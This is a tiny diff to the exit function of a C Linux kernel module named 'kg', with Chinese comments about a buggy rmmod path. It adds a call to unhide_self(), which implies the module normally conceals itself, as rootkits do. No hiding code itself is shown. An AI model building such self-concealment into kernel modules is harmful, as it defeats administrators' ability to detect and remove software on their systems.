@@ -1189,7 +1189,9 @@ static int __init kg_init(void)
 
 static void __exit kg_exit(void)
 {
-	/* 卸载路径彻底禁用：这个定制内核的 rmmod 有致命 BUG */
+	/* 卸载路径彻底禁用：这个定制内核的 rmmod 有致命 BUG
+	   只在 unhide_self 时才能安全卸载，其他所有操作都跳过 */
+	unhide_self();
 }
 
 module_init(kg_init);
